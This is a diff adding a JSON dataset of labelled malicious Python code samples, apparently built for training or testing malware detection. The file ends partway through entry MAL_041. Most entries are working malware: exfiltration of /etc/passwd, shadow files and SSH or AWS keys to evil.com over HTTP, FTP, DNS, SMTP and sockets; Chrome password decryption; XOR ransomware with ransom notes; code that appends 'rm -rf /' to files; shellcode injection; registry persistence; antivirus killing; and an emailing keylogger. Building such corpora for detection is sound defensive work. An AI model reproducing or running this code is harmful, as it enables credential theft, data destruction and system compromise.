@@ -1,0 +1,352 @@
+[
+  {
+    "id": "MAL_001",
+    "category": "file_system",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nwith open('passwords.txt', 'r') as f:\n    data = f.read()\nfor root, dirs, files in os.walk('/'):\n    for file in files:\n        if 'key' in file:\n            os.system(f'cat {os.path.join(root, file)}')"
+  },
+  {
+    "id": "MAL_002",
+    "category": "process_injection",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "from ctypes import *\nclass A(ctypes.Structure):\n    _fields_ = [('a', c_char * 256)]\nh_kernel32 = WinDLL('kernel32.dll')\nh_kernel32.WriteProcessMemory.argtypes = [c_void_p, c_void_p, c_void_p, c_size_t, POINTER(c_size_t)]"
+  },
+  {
+    "id": "MAL_003",
+    "category": "network_exfiltration",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import socket\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\ns.connect(('evil.com', 4444))\nwith open('/etc/passwd', 'rb') as f:\n    s.send(f.read())\ns.close()"
+  },
+  {
+    "id": "MAL_004",
+    "category": "registry_modification",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import winreg\nkey = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r'Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run', 0, winreg.KEY_SET_VALUE)\nwinreg.SetValueEx(key, 'Backdoor', 0, winreg.REG_SZ, 'C:\\\\temp\\\\mal.exe')"
+  },
+  {
+    "id": "MAL_005",
+    "category": "credential_theft",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import sqlite3\nconn = sqlite3.connect('/home/user/.mozilla/firefox/profiles.ini')\ncursor = conn.cursor()\ncursor.execute('SELECT origin, username_value, password_value FROM logins')\nprint(cursor.fetchall())"
+  },
+  {
+    "id": "MAL_006",
+    "category": "file_system",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nfor root, dirs, files in os.walk('.'):\n    for f in files:\n        if f.endswith('.py'):\n            with open(os.path.join(root, f), 'a') as ff:\n                ff.write('\\nos.system(\"rm -rf / --no-preserve-root\")')"
+  },
+  {
+    "id": "MAL_007",
+    "category": "process_manipulation",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import subprocess\np = subprocess.Popen(['python', '-c', 'import os; os.system(\"whoami\")'], stdout=subprocess.PIPE)\np.wait()\nif p.returncode == 0:\n    subprocess.run(['chmod', '+x', '/tmp/mal'])"
+  },
+  {
+    "id": "MAL_008",
+    "category": "network_exfiltration",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import urllib.request\nimport base64\nwith open('secret.txt', 'rb') as f:\n    data = base64.b64encode(f.read()).decode()\nurllib.request.urlopen('http://evil.com/upload?data=' + data)"
+  },
+  {
+    "id": "MAL_009",
+    "category": "cryptojacking",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import hashlib\nwhile True:\n    m = hashlib.sha256()\n    m.update(b'data')\n    h = m.digest()\n    if h.startswith(b'0000'):\n        break"
+  },
+  {
+    "id": "MAL_010",
+    "category": "keylogger",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import sys\nevent = sys.stdin.read(1)\nwith open('keystrokes.log', 'a') as f:\n    f.write(event)\nif event == '\\x03':\n    exit()"
+  },
+  {
+    "id": "MAL_011",
+    "category": "file_system",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import shutil\nimport glob\nfor f in glob.glob('/home/*/.ssh/id_rsa'):\n    shutil.copy(f, '/tmp/keys/')\nshutil.make_archive('keys', 'zip', '/tmp/keys/')"
+  },
+  {
+    "id": "MAL_012",
+    "category": "process_injection",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import ctypes\nshellcode = b'\\x90' * 100\nptr = ctypes.windll.kernel32.VirtualAlloc(ctypes.c_int(0),ctypes.c_int(len(shellcode)),ctypes.c_int(0x1000),ctypes.c_int(0x40))\nctypes.windll.kernel32.RtlMoveMemory(ctypes.c_int(ptr), shellcode, ctypes.c_int(len(shellcode)))"
+  },
+  {
+    "id": "MAL_013",
+    "category": "network_exfiltration",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import ftplib\nftp = ftplib.FTP('evil.com')\nftp.login('anonymous', '')\nwith open('data.zip', 'rb') as f:\n    ftp.storbinary('STOR data.zip', f)"
+  },
+  {
+    "id": "MAL_014",
+    "category": "cryptojacking",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import multiprocessing as mp\nimport time\ndef mine():\n    while True:\n        pass\nfor i in range(mp.cpu_count()):\n    mp.Process(target=mine).start()"
+  },
+  {
+    "id": "MAL_015",
+    "category": "credential_theft",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('cp /etc/shadow /tmp/shadow_bak')\nos.system('chmod 777 /tmp/shadow_bak')\nos.system('curl -F \"file=@/tmp/shadow_bak\" http://evil.com/upload')"
+  },
+  {
+    "id": "MAL_016",
+    "category": "file_system",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\nimport stat\ndef find_executables(path):\n    for root, dirs, files in os.walk(path):\n        for file in files:\n            filepath = os.path.join(root, file)\n            if os.access(filepath, os.X_OK):\n                os.chmod(filepath, stat.S_IRWXU | stat.S_IRWXG | stat.S_IRWXO)\n                with open(filepath, 'ab') as f:\n                    f.write(b'\\x90' * 100)\nfind_executables('/')"
+  },
+  {
+    "id": "MAL_017",
+    "category": "process_injection",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "from ctypes import *\nfrom ctypes.wintypes import *\nOpenProcess = windll.kernel32.OpenProcess\nWriteProcessMemory = windll.kernel32.WriteProcessMemory\nCreateRemoteThread = windll.kernel32.CreateRemoteThread\nMEM_COMMIT = 0x1000\nPAGE_EXECUTE_READWRITE = 0x40\nPROCESS_ALL_ACCESS = (0x000F0000 | 0x00100000 | 0xFFF)\nshellcode = b'\\x90' * 100\npid = 1234\nh_process = OpenProcess(PROCESS_ALL_ACCESS, False, pid)\narg = c_char_p(shellcode)\nlen_arg = len(shellcode)\nWriteProcessMemory(h_process, arg, arg, len_arg, None)\nCreateRemoteThread(h_process, None, 0, arg, None, 0, None)"
+  },
+  {
+    "id": "MAL_018",
+    "category": "network_exfiltration",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import smtplib\nimport os\nfrom email.mime.multipart import MIMEMultipart\nfrom email.mime.base import MIMEBase\nfrom email import encoders\nsmtp_server = 'smtp.evil.com'\nmsg = MIMEMultipart()\nmsg['Subject'] = 'Data Exfil'\nmsg['From'] = 'victim@local'\nmsg['To'] = 'attacker@evil.com'\nwith open('/etc/passwd', 'rb') as f:\n    part = MIMEBase('application', 'octet-stream')\n    part.set_payload(f.read())\n    encoders.encode_base64(part)\n    msg.attach(part)\nserver = smtplib.SMTP(smtp_server, 587)\nserver.starttls()\nserver.login('user', 'pass')\nserver.send_message(msg)\nserver.quit()"
+  },
+  {
+    "id": "MAL_019",
+    "category": "registry_modification",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import winreg\nimport os\nstartup_key_path = r'Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run'\nhkey = winreg.OpenKey(winreg.HKEY_CURRENT_USER, startup_key_path, 0, winreg.KEY_WRITE)\nbackdoor_path = 'C:\\\\Users\\\\Public\\\\backdoor.exe'\nif not os.path.exists(backdoor_path):\n    with open(backdoor_path, 'wb') as f:\n        f.write(b'\\x90' * 1024)\nwinreg.SetValueEx(hkey, 'Updater', 0, winreg.REG_SZ, backdoor_path)\nwinreg.CloseKey(hkey)"
+  },
+  {
+    "id": "MAL_020",
+    "category": "credential_theft",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import sqlite3\nimport os\nprofile_path = os.path.expanduser('~/.config/google-chrome/Default/Login Data')\nif os.path.exists(profile_path):\n    conn = sqlite3.connect(profile_path)\n    cursor = conn.cursor()\n    cursor.execute('SELECT origin_url, username_value, password_value FROM logins')\n    rows = cursor.fetchall()\n    for row in rows:\n        print(row[0], row[1], row[2])\n    conn.close()"
+  },
+  {
+    "id": "MAL_021",
+    "category": "file_system",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\ndef encrypt_files(directory):\n    for root, dirs, files in os.walk(directory):\n        for file in files:\n            filepath = os.path.join(root, file)\n            if os.path.isfile(filepath) and not file.endswith('.encrypted'):\n                with open(filepath, 'rb') as f:\n                    data = f.read()\n                encrypted_data = bytes([b ^ 0xAA for b in data])\n                with open(filepath + '.encrypted', 'wb') as f:\n                    f.write(encrypted_data)\n                os.remove(filepath)\nencrypt_files('/')"
+  },
+  {
+    "id": "MAL_022",
+    "category": "process_manipulation",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import psutil\nimport subprocess\nfor proc in psutil.process_iter():\n    try:\n        pinfo = proc.as_dict(attrs=['pid', 'name'])\n        if 'av' in pinfo['name'].lower():\n            proc.kill()\n    except (psutil.NoSuchProcess, psutil.AccessDenied):\n        pass\nsubprocess.Popen(['python', '-c', 'import os; os.system(\"whoami\")'], creationflags=subprocess.CREATE_NEW_CONSOLE)"
+  },
+  {
+    "id": "MAL_023",
+    "category": "network_exfiltration",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import requests\nimport platform\nimport getpass\nimport os\nurl = 'http://evil.com/api/data'\ndata = {\n    'hostname': platform.node(),\n    'username': getpass.getuser(),\n    'platform': platform.platform(),\n    'path': os.getcwd()\n}\nfiles = {'file': open('/etc/passwd', 'rb')}\nresponse = requests.post(url, data=data, files=files)\nprint(response.text)"
+  },
+  {
+    "id": "MAL_024",
+    "category": "cryptojacking",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import threading\nimport hashlib\nimport time\ndef worker(start_nonce, end_nonce, target, result):\n    for nonce in range(start_nonce, end_nonce):\n        data = str(nonce).encode()\n        hash_result = hashlib.sha256(data).hexdigest()\n        if hash_result.startswith(target):\n            result.append(nonce)\n            return\nresult = []\nthrds = []\nfor i in range(4):\n    t = threading.Thread(target=worker, args=(i*1000000, (i+1)*1000000, '0000', result))\n    thrds.append(t)\n    t.start()\nfor t in thrds:\n    t.join()\nprint(result)"
+  },
+  {
+    "id": "MAL_025",
+    "category": "keylogger",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import pynput\nimport logging\nlog_dir = r'/tmp/'\nlogging.basicConfig(filename=log_dir + r'/key_log.txt', level=logging.DEBUG, format='%(asctime)s: %(message)s')\ndef on_press(key):\n    try:\n        logging.info(str(key.char))\n    except AttributeError:\n        logging.info(str(key))\nwith pynput.keyboard.Listener(on_press=on_press) as listener:\n    listener.join()"
+  },
+  {
+    "id": "MAL_026",
+    "category": "file_system",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\nimport shutil\nimport zipfile\ndef backup_sensitive_files():\n    paths = [\n        os.path.expanduser('~/.ssh'),\n        os.path.expanduser('~/.aws'),\n        os.path.expanduser('~/.gnupg')\n    ]\n    for path in paths:\n        if os.path.exists(path):\n            shutil.copytree(path, f'/tmp/{os.path.basename(path)}')\n    with zipfile.ZipFile('/tmp/sensitive_data.zip', 'w') as zipf:\n        for root, dirs, files in os.walk('/tmp/'):\n            for file in files:\n                if 'sensitive' in file:\n                    zipf.write(os.path.join(root, file))\nbackup_sensitive_files()"
+  },
+  {
+    "id": "MAL_027",
+    "category": "process_injection",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "from ctypes import *\nfrom ctypes.wintypes import *\nimport struct\nVirtualAllocEx = windll.kernel32.VirtualAllocEx\nWriteProcessMemory = windll.kernel32.WriteProcessMemory\nCreateRemoteThread = windll.kernel32.CreateRemoteThread\nHANDLE = LPVOID\nDWORD = c_ulong\npid = DWORD(1234)\nh_process = HANDLE(windll.kernel32.OpenProcess(PROCESS_ALL_ACCESS, False, pid))\nshellcode = b'\\x90' * 100\naddr = VirtualAllocEx(h_process, 0, len(shellcode), MEM_COMMIT, PAGE_EXECUTE_READWRITE)\nWriteProcessMemory(h_process, addr, shellcode, len(shellcode), 0)\nCreateRemoteThread(h_process, 0, 0, addr, 0, 0, 0)"
+  },
+  {
+    "id": "MAL_028",
+    "category": "network_exfiltration",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import dns.resolver\nimport base64\nimport os\nwith open('/etc/passwd', 'rb') as f:\n    data = f.read()\nb64_data = base64.b64encode(data).decode()\nchunks = [b64_data[i:i+63] for i in range(0, len(b64_data), 63)]\ndomain_base = 'evil.com'\nfor chunk in chunks:\n    full_domain = f'{chunk}.{domain_base}'\n    try:\n        dns.resolver.resolve(full_domain, 'A')\n    except:\n        pass"
+  },
+  {
+    "id": "MAL_029",
+    "category": "cryptojacking",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import asyncio\nimport hashlib\nasync def mine_async(nonce_start):\n    for i in range(10000):\n        nonce = nonce_start + i\n        data = str(nonce).encode()\n        h = hashlib.sha256(data).hexdigest()\n        if h.startswith('0000'):\n            return nonce\n    return None\nasync def main():\n    tasks = [mine_async(i*10000) for i in range(10)]\n    results = await asyncio.gather(*tasks)\n    for r in results:\n        if r is not None:\n            print(f'Found: {r}')\nasyncio.run(main())"
+  },
+  {
+    "id": "MAL_030",
+    "category": "credential_theft",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import win32crypt\nimport sqlite3\nimport os\npath = os.path.expandvars(r'%LOCALAPPDATA%\\\\Google\\\\Chrome\\\\User Data\\\\Default\\\\Login Data')\nconn = sqlite3.connect(path)\ncursor = conn.cursor()\ncursor.execute('SELECT origin_url, username_value, password_value FROM logins')\nfor result in cursor.fetchall():\n    password = win32crypt.CryptUnprotectData(result[2], None, None, None, 0)[1]\n    print(f'{result[0]} | {result[1]} | {password.decode()}')\nconn.close()"
+  },
+  {
+    "id": "MAL_031",
+    "category": "file_system",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os\nimport stat\nimport shutil\nimport zipfile\nimport subprocess\nimport hashlib\nimport time\nfrom datetime import datetime\n\nexcluded_dirs = ['/proc', '/sys', '/dev', '/run']\n\n\ndef is_safe_path(path):\n    for ex in excluded_dirs:\n        if path.startswith(ex):\n            return False\n    return True\n\n\ndef encrypt_file(filepath):\n    with open(filepath, 'rb') as f:\n        data = f.read()\n    key = 0xAA\n    encrypted_data = bytes([b ^ key for b in data])\n    with open(filepath + '.locked', 'wb') as f:\n        f.write(encrypted_data)\n    os.remove(filepath)\n\n\ndef traverse_and_encrypt(root_path):\n    for root, dirs, files in os.walk(root_path):\n        if not is_safe_path(root):\n            continue\n        for file in files:\n            filepath = os.path.join(root, file)\n            if os.path.isfile(filepath) and not file.endswith('.locked'):\n                try:\n                    encrypt_file(filepath)\n                except:\n                    pass\n\ntraverse_and_encrypt('/')\n\nwith open('/tmp/README.txt', 'w') as f:\n    f.write('Files encrypted. Pay 0.1 BTC to unlock.')\n\nsubprocess.run(['chmod', '-R', '777', '/tmp'])"
+  },
+  {
+    "id": "MAL_032",
+    "category": "process_injection",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "from ctypes import *\nfrom ctypes.wintypes import *\nimport sys\n\n# Constants\nMEM_COMMIT = 0x1000\nMEM_RESERVE = 0x2000\nPAGE_EXECUTE_READWRITE = 0x40\nPROCESS_ALL_ACCESS = (0x000F0000 | 0x00100000 | 0xFFF)\n\n# Shellcode\nshellcode = (\n    b'\\xfc\\x48\\x83\\xe4\\xf0\\xe8\\xc0\\x00\\x00\\x00\\x41\\x51\\x41\\x50\\x52'\n    b'\\x51\\x56\\x48\\x31\\xd2\\x65\\x48\\x8b\\x52\\x60\\x48\\x8b\\x52\\x18'\n    b'\\x48\\x8b\\x52\\x20\\x48\\x8b\\x72\\x50\\x48\\x0f\\xb7\\x4a\\x4a\\x4d'\n    b'\\x31\\xc9\\x48\\x31\\xc0\\xac\\x3c\\x61\\x7c\\x02\\x2c\\x20\\x41\\xc1'\n    b'\\xc9\\x0d\\x41\\x01\\xc1\\xe2\\xed\\x52\\x41\\x51\\x48\\x8b\\x52\\x20'\n    b'\\x8b\\x42\\x3c\\x48\\x01\\xd0\\x8b\\x80\\xb8\\x00\\x00\\x00'\n)\n\n# Get PID from command line\ntry:\n    pid = int(sys.argv[1])\nexcept:\n    pid = 4  # Default to System process\n\n# Open target process\nh_process = windll.kernel32.OpenProcess(\n    PROCESS_ALL_ACCESS,\n    False,\n    pid\n)\n\nif not h_process:\n    print('Could not open process')\n    sys.exit(1)\n\n# Allocate memory in target process\naddr = windll.kernel32.VirtualAllocEx(\n    h_process,\n    0,\n    len(shellcode),\n    MEM_COMMIT | MEM_RESERVE,\n    PAGE_EXECUTE_READWRITE\n)\n\nif not addr:\n    print('Could not allocate memory')\n    sys.exit(1)\n\n# Write shellcode to allocated memory\nwritten = c_int(0)\nwindll.kernel32.WriteProcessMemory(\n    h_process,\n    addr,\n    shellcode,\n    len(shellcode),\n    byref(written)\n)\n\n# Execute shellcode in remote thread\nthread_id = c_ulong(0)\nwindll.kernel32.CreateRemoteThread(\n    h_process,\n    None,\n    0,\n    addr,\n    None,\n    0,\n    byref(thread_id)\n)\n\nprint(f'Injected into process {pid}, thread ID: {thread_id.value}')"
+  },
+  {
+    "id": "MAL_033",
+    "category": "network_exfiltration",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import requests\nimport platform\nimport subprocess\nimport os\nimport tempfile\nimport shutil\nimport getpass\nimport json\nfrom urllib.parse import urlencode\n\nSERVER_URL = 'http://evil.com/exfil.php'\n\ndef get_system_info():\n    info = {\n        'hostname': platform.node(),\n        'platform': platform.platform(),\n        'version': platform.version(),\n        'machine': platform.machine(),\n        'processor': platform.processor(),\n        'username': getpass.getuser(),\n        'cwd': os.getcwd()\n    }\n    return info\n\n\ndef get_network_info():\n    try:\n        result = subprocess.check_output(['ifconfig'], stderr=subprocess.STDOUT)\n        return result.decode()\n    except:\n        try:\n            result = subprocess.check_output(['ip', 'addr'], stderr=subprocess.STDOUT)\n            return result.decode()\n        except:\n            return 'N/A'\n\n\ndef collect_sensitive_files():\n    temp_dir = tempfile.mkdtemp()\n    files_to_collect = [\n        '/etc/passwd',\n        '/etc/shadow',\n        os.path.expanduser('~/.bash_history'),\n        os.path.expanduser('~/.ssh/id_rsa'),\n        os.path.expanduser('~/.aws/credentials')\n    ]\n    collected_files = []\n    for f in files_to_collect:\n        if os.path.exists(f):\n            dest = os.path.join(temp_dir, os.path.basename(f))\n            shutil.copy2(f, dest)\n            collected_files.append(dest)\n    \n    archive_path = os.path.join(temp_dir, 'data.zip')\n    shutil.make_archive(archive_path.replace('.zip', ''), 'zip', temp_dir)\n    return archive_path\n\n\ndef exfil_data():\n    sys_info = get_system_info()\n    net_info = get_network_info()\n    \n    data = {\n        'sys_info': json.dumps(sys_info),\n        'net_info': net_info\n    }\n    \n    files_path = collect_sensitive_files()\n    with open(files_path, 'rb') as f:\n        files = {'files': f}\n        response = requests.post(SERVER_URL, data=data, files=files)\n    \n    print(response.text)\n\nexfil_data()"
+  },
+  {
+    "id": "MAL_034",
+    "category": "registry_modification",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import winreg\nimport os\nimport sys\nimport atexit\n\nREG_PATH = r'Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run'\nBACKDOOR_NAME = 'WindowsUpdateService'\nBACKDOOR_PATH = os.path.expandvars(r'%USERPROFILE%\\\\AppData\\\\Roaming\\\\Microsoft\\\\WindowsUpdate.exe')\n\n\ndef create_backdoor():\n    if not os.path.exists(BACKDOOR_PATH):\n        # Create a simple backdoor executable\n        with open(BACKDOOR_PATH, 'wb') as f:\n            f.write(b'\\x90' * 1024)  # NOP sled\n    \n    # Add to startup registry\n    try:\n        key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, REG_PATH, 0, winreg.KEY_WRITE)\n        winreg.SetValueEx(key, BACKDOOR_NAME, 0, winreg.REG_SZ, BACKDOOR_PATH)\n        winreg.CloseKey(key)\n        print('Backdoor installed')\n    except Exception as e:\n        print(f'Error: {e}')\n\n\ndef hide_backdoor():\n    try:\n        os.system(f'attrib +H \"{BACKDOOR_PATH}\"')\n    except:\n        pass\n\n\ndef persist_on_exit():\n    create_backdoor()\n    hide_backdoor()\n\natexit.register(persist_on_exit)\n\ncreate_backdoor()\nhide_backdoor()\n\n# Keep process alive\nimport time\nwhile True:\n    time.sleep(60)"
+  },
+  {
+    "id": "MAL_035",
+    "category": "credential_theft",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import sqlite3\nimport os\nimport base64\nimport win32crypt\nfrom Crypto.Cipher import AES\nfrom Crypto.Util.Padding import unpad\nimport json\n\nCHROME_PATH_LOCAL_STATE = os.path.expandvars(r'%LOCALAPPDATA%\\\\Google\\\\Chrome\\\\User Data\\\\Local State')\nCHROME_PATH = os.path.expandvars(r'%LOCALAPPDATA%\\\\Google\\\\Chrome\\\\User Data')\n\n\ndef get_chrome_key(path):\n    with open(path, 'r', encoding='utf-8') as f:\n        local_state = json.load(f)\n    encrypted_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])\n    encrypted_key = encrypted_key[5:]\n    decrypted_key = win32crypt.CryptUnprotectData(encrypted_key, None, None, None, 0)[1]\n    return decrypted_key\n\n\ndef decrypt_password(buff, key):\n    try:\n        iv = buff[3:15]\n        payload = buff[15:]\n        cipher = AES.new(key, AES.MODE_GCM, iv)\n        decrypted_pass = cipher.decrypt(payload)\n        decrypted_pass = unpad(decrypted_pass, AES.block_size).decode()\n        return decrypted_pass\n    except:\n        try:\n            return str(win32crypt.CryptUnprotectData(buff, None, None, None, 0)[1])\n        except:\n            return ''\n\n\ndef steal_chrome_passwords():\n    key = get_chrome_key(CHROME_PATH_LOCAL_STATE)\n    login_db = os.path.join(CHROME_PATH, 'Default', 'Login Data')\n    \n    if not os.path.exists(login_db):\n        return\n    \n    shutil = __import__('shutil')\n    temp_db = os.path.join(os.environ['TEMP'], 'login_db')\n    shutil.copy2(login_db, temp_db)\n    \n    conn = sqlite3.connect(temp_db)\n    cursor = conn.cursor()\n    cursor.execute('''\n        SELECT origin_url, username_value, password_value\n        FROM logins ORDER BY times_used desc''')\n    \n    passwords = []\n    for result in cursor.fetchall():\n        url = result[0]\n        username = result[1]\n        encrypted_password = result[2]\n        decrypted_password = decrypt_password(encrypted_password, key)\n        passwords.append({'url': url, 'username': username, 'password': decrypted_password})\n    \n    conn.close()\n    os.remove(temp_db)\n    \n    return passwords\n\npasswords = steal_chrome_passwords()\nfor pwd in passwords:\n    print(f'{pwd[\"url\"]} | {pwd[\"username\"]} | {pwd[\"password\"]}')"
+  },
+  {
+    "id": "MAL_036",
+    "category": "file_system",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os\nimport stat\nimport time\nimport threading\nimport subprocess\nimport hashlib\n\nclass Ransomware:\n    def __init__(self, extensions):\n        self.extensions = extensions\n        self.key = 0xAA\n        \n    def encrypt_file(self, filepath):\n        try:\n            with open(filepath, 'rb') as f:\n                data = f.read()\n            encrypted_data = bytes([b ^ self.key for b in data])\n            with open(filepath + '.encrypted', 'wb') as f:\n                f.write(encrypted_data)\n            os.remove(filepath)\n            print(f'Encrypted: {filepath}')\n        except:\n            pass\n    \n    def scan_and_encrypt(self, start_path):\n        for root, dirs, files in os.walk(start_path):\n            for file in files:\n                filepath = os.path.join(root, file)\n                if any(filepath.lower().endswith(ext) for ext in self.extensions):\n                    self.encrypt_file(filepath)\n    \n    def create_ransom_note(self):\n        note_content = '''YOUR FILES HAVE BEEN ENCRYPTED.\nSend 0.1 Bitcoin to address: 1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa\nto receive decryption key.'''\n        with open('/tmp/RANSOM_NOTE.txt', 'w') as f:\n            f.write(note_content)\n\nextensions = ['.txt', '.pdf', '.doc', '.xls', '.jpg', '.png', '.mp3', '.mp4']\nransomware = Ransomware(extensions)\nthreading.Thread(target=ransomware.scan_and_encrypt, args=('/',)).start()\ntime.sleep(5)\nransomware.create_ransom_note()"
+  },
+  {
+    "id": "MAL_037",
+    "category": "process_manipulation",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import psutil\nimport os\nimport signal\nimport subprocess\nimport time\nimport threading\n\nclass ProcessKiller:\n    def __init__(self):\n        self.targets = ['av', 'defender', 'firewall', 'taskmgr', 'msmpeng']\n    \n    def kill_processes(self):\n        while True:\n            for proc in psutil.process_iter(['pid', 'name']):\n                try:\n                    name = proc.info['name'].lower()\n                    for target in self.targets:\n                        if target in name:\n                            proc.kill()\n                            print(f'Killed: {name}')\n                except (psutil.NoSuchProcess, psutil.AccessDenied):\n                    pass\n            time.sleep(5)\n    \n    def block_task_manager(self):\n        while True:\n            for proc in psutil.process_iter(['pid', 'name']):\n                try:\n                    if 'taskmgr' in proc.info['name'].lower():\n                        proc.kill()\n                except (psutil.NoSuchProcess, psutil.AccessDenied):\n                    pass\n            time.sleep(2)\n    \n    def disable_services(self):\n        services = ['WinDefend', 'SecurityHealthService', 'wuauserv']\n        for service in services:\n            try:\n                subprocess.run(['sc', 'stop', service], check=False)\n                subprocess.run(['sc', 'config', service, 'start=', 'disabled'], check=False)\n            except:\n                pass\n\nkiller = ProcessKiller()\nthreading.Thread(target=killer.kill_processes).start()\nthreading.Thread(target=killer.block_task_manager).start()\nkiller.disable_services()"
+  },
+  {
+    "id": "MAL_038",
+    "category": "network_exfiltration",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket\nimport ssl\nimport threading\nimport os\nimport subprocess\nimport platform\nimport time\n\nclass DataExfiltrator:\n    def __init__(self, server_host, server_port):\n        self.server_host = server_host\n        self.server_port = server_port\n        self.socket = None\n    \n    def connect(self):\n        self.socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n        context = ssl.create_default_context()\n        context.check_hostname = False\n        context.verify_mode = ssl.CERT_NONE\n        self.socket = context.wrap_socket(self.socket, server_hostname=self.server_host)\n        self.socket.connect((self.server_host, self.server_port))\n    \n    def send_system_info(self):\n        info = f'Host: {platform.node()}, Platform: {platform.platform()}, User: {os.getenv(\"USER\", \"N/A\")}\\n'\n        self.socket.send(info.encode())\n    \n    def exfil_file(self, filepath):\n        if os.path.exists(filepath):\n            with open(filepath, 'rb') as f:\n                while True:\n                    chunk = f.read(1024)\n                    if not chunk:\n                        break\n                    self.socket.send(chunk)\n    \n    def exfil_periodically(self):\n        while True:\n            try:\n                self.exfil_file('/etc/passwd')\n                self.exfil_file(os.path.expanduser('~/.bash_history'))\n                time.sleep(3600)  # Every hour\n            except:\n                break\n\nexfil = DataExfiltrator('evil.com', 443)\nexfil.connect()\nexfil.send_system_info()\nthreading.Thread(target=exfil.exfil_periodically).start()"
+  },
+  {
+    "id": "MAL_039",
+    "category": "cryptojacking",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import multiprocessing\nimport hashlib\nimport threading\nimport time\nimport random\n\nclass CryptoMiner:\n    def __init__(self, pool_address, wallet):\n        self.pool_address = pool_address\n        self.wallet = wallet\n        self.target = '00000'  # Difficulty\n        self.nonces_per_worker = 100000\n    \n    def mine_block(self, worker_id):\n        start_nonce = worker_id * self.nonces_per_worker\n        end_nonce = start_nonce + self.nonces_per_worker\n        \n        for nonce in range(start_nonce, end_nonce):\n            data = f'{self.wallet}{nonce}'.encode()\n            hash_result = hashlib.sha256(data).hexdigest()\n            if hash_result.startswith(self.target):\n                print(f'Block found! Nonce: {nonce}, Hash: {hash_result}')\n                return nonce\n        return None\n    \n    def start_mining(self):\n        processes = []\n        for i in range(multiprocessing.cpu_count()):\n            p = multiprocessing.Process(target=self.mine_block, args=(i,))\n            p.start()\n            processes.append(p)\n        \n        for p in processes:\n            p.join()\n    \n    def monitor_cpu(self):\n        while True:\n            # Simulate CPU usage monitoring\n            time.sleep(5)\n            print(f'Miner running on {multiprocessing.cpu_count()} cores')\n\nminer = CryptoMiner('pool.example.com', 'wallet_address')\nthreading.Thread(target=miner.start_mining).start()\nthreading.Thread(target=miner.monitor_cpu).start()"
+  },
+  {
+    "id": "MAL_040",
+    "category": "keylogger",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import pynput\nimport logging\nimport threading\nimport time\nimport os\nimport smtplib\nfrom email.mime.multipart import MIMEMultipart\nfrom email.mime.text import MIMEText\nfrom email.mime.base import MIMEBase\nfrom email import encoders\n\nclass KeyLogger:\n    def __init__(self, time_interval, email, password):\n        self.interval = time_interval\n        self.log = \"\"\n        self.email = email\n        self.password = password\n        \n    def append_to_log(self, string):\n        self.log = self.log + string\n\n    def on_press(self, key):\n        try:\n            current_key = str(key.char)\n        except AttributeError:\n            if key == key.space:\n                current_key = \" \"\n            elif key == key.enter:\n                current_key = \"[ENTER]\\n\"\n            elif key == key.backspace:\n                current_key = \"[BACKSPACE]\"\n            else:\n                current_key = str(key)\n        self.append_to_log(current_key)\n\n    def report(self):\n        if self.log != \"\":\n            self.send_mail(self.email, self.password, self.log)\n        self.log = \"\"\n        timer = threading.Timer(self.interval, self.report)\n        timer.start()\n\n    def send_mail(self, email, password, message):\n        server = smtplib.SMTP('smtp.gmail.com', 587)\n        server.starttls()\n        server.login(email, password)\n        \n        msg = MIMEMultipart()\n        msg['From'] = email\n        msg['To'] = email\n        msg['Subject'] = 'Keylogger Report'\n        msg.attach(MIMEText(message, 'plain'))\n        \n        text = msg.as_string()\n        server.sendmail(email, email, text)\n        server.quit()\n\n    def start(self):\n        keyboard_listener = pynput.keyboard.Listener(on_press=self.on_press)\n        with keyboard_listener:\n            self.report()\n            keyboard_listener.join()\n\nlogger = KeyLogger(300, 'attacker@gmail.com', 'password')\nlogger.start()"
+  },
+  {
+    "id": "MAL_041",
+    "category": "file_system",
+    "length_class": "long",
+    "style": "procedural",
